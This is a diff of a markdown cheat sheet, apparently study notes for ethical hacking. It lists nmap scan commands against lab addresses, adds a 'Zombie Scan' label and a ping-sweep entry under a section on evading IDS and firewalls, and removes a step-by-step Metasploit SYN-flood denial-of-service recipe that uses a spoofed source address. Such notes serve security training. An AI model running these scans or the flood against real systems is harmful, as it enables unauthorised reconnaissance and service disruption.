@@ -27,7 +27,7 @@ zenmap (Official nmap Security Scanner GUI): https://nmap.org/zenmap/
 | `nmap -sA -v 10.10.1.22` | ACK flag probe scan (have filtered ports -> stateful firewall is on) |
 | `nmap -sU -v 10.10.1.22` | UDP scan (no response -> port is open) |
 | `nmap -sN -T4 -A -v 10.10.1.9` | Null scan |
-| `nmap -sI -v 10.10.1.22` | IDLE/IPID Header Scan |
+| `nmap -sI -v 10.10.1.22` | IDLE/IPID Header Scan (Zombie Scan) |
 | `nmap -sY -v 10.10.1.22` | SCTP INIT Scan (INIT+ACK -> port is open) |
 | `nmap -sZ -v 10.10.1.22` | SCTP COOKIE ECHO Scan (no response -> port is open) |
 
@@ -86,26 +86,8 @@ Enable aggressive scan by using `-A` option.
 |--|--|--|
 | `nmap --script=sniffer-detect 10.10.1.19` || Check if the target system is in promiscuous mode. |
 
-# Denial-of-Service
+# Evading IDS, Firewalls, and Honeypots
 
-## Perform a DoS Attack (SYN Flooding) on a Target Host using Metasploit
-
-```bash
-# check victim
-nmap -p 21 10.10.1.11
-
-# attack
-msfconsole
-use auxiliary/dos/tcp/synflood
-show options
-
-set RPORT 21
-
-# Target IP Address
-set RHOST 10.10.1.11
-
-# Spoofable IP Address
-set SHOST 10.10.1.19
-
-exploit
-```
+| Command | Service | Note |
+|--|--|--|
+| `nmap -sP 10.10.1.0/24` || Ping Sweep scan on the subnet to discover the live machines in the network. |
